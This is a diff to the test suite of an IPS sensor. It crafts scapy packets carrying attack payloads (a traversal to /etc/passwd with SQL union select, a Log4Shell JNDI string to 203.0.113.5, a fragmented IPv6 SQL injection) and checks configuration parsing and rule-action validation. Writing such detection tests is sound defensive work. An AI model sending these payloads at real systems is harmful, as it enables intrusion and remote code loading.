@@ -55,7 +55,7 @@ def _rust_events(pcap: Path, out: Path, env: dict) -> list[dict]:
 
 
 def _edge_packets() -> list:
-    from scapy.all import IP, TCP, UDP, Ether, IPv6, Raw, ICMP
+    from scapy.all import ICMP, IP, TCP, UDP, Ether, IPv6, IPv6ExtHdrFragment, Raw, fragment6
 
     def eth(p):
         return Ether(src="02:00:00:00:00:01", dst="02:00:00:00:00:02") / p
@@ -80,6 +80,10 @@ def _edge_packets() -> list:
             / Raw(b"GET /..%2f..%2fetc%2fpasswd?q=1+union+select HTTP/1.1")),             # several rules
         eth(IP(src=c4, dst=s4) / TCP(sport=40011, dport=389, flags="PA")
             / Raw(b"${jndi:ldap://203.0.113.5/a}")),
+        # The first piece has the ports and the attack; the second has neither.
+        *(eth(f) for f in fragment6(
+            IPv6(src=c6, dst=s6) / IPv6ExtHdrFragment() / UDP(sport=40012, dport=80)
+            / Raw(sqli + b"x" * 1500), 1280)),
     ]
     for i, p in enumerate(pkts):
         p.time = ec.BASE_TIME + i
@@ -124,6 +128,8 @@ def test_edge_packets_are_what_the_sensor_should_see(tmp_path):
     assert by_port[40007]["rules"] == []            # inspected, no rule on 8081
     assert by_port[40009]["rules"]                  # ſ folds to s
     assert len(by_port[40010]["rules"]) >= 2
+    assert by_port[40012]["rules"]                  # first IPv6 fragment
+    assert len(by_port) == 11                       # and nothing made of the second
 
 
 CONFIG_ENVS = [
@@ -145,9 +151,16 @@ CONFIG_ENVS = [
     {"IPS_QUEUE_MAXSIZE": "500", "IPS_NUM_WORKERS": "8"},
     {"IPS_DECODE_PAYLOADS": "0", "IPS_SIEM_EMIT": "0"},
     {"IPS_EXTRA_PORTS": "3000,5433:5432"},
+    {"IPS_EXTRA_PORTS": "443:80"},
     {"IPS_EXTRA_PORTS": "3000:9999"},
     {"IPS_EXTRA_PORTS": "http"},
     {"IPS_INTERFACE": "eth0", "SOC_INGEST_HOST": "192.0.2.50", "SOC_INGEST_PORT": "6000"},
+    {"SOC_INGEST_PORT": "514O"},
+    {"SOC_INGEST_PORT": "0"},
+    {"SOC_INGEST_PORT": "70000"},
+    {"SOC_INGEST_PORT": " 5140"},
+    {"SOC_INGEST_PORT": ""},
+    {"SOC_INGEST_PORT": "514O", "IPS_SIEM_EMIT": "0"},
 ]
 
 
@@ -161,6 +174,21 @@ def test_config_is_read_the_same_way(tmp_path, extra):
                         env=env, capture_output=True, text=True)
     assert json.loads(rs.stdout) == json.loads(py.stdout)
     assert rs.returncode == py.returncode
+
+
+@needs_ipsd
+@pytest.mark.parametrize("action", ["Block", "drop", ""])
+def test_an_unknown_action_is_refused_in_the_same_words(tmp_path, action):
+    import Configurations.config as config
+
+    bad = tmp_path / "rules.json"
+    bad.write_text(json.dumps([{"name": "x", "pattern": "y", "ports": [80], "action": action}]))
+    with pytest.raises(RuntimeError) as py:
+        config.load_rules(str(bad))
+    rs = subprocess.run([str(IPSD), "config", "--dump", "--rules", str(bad)], cwd=IPS_ROOT,
+                        env=_clean_env(), capture_output=True, text=True)
+    assert rs.returncode == 1
+    assert json.loads(rs.stdout)["error"] == str(py.value)
 
 
 def test_matcher_vectors_are_current():
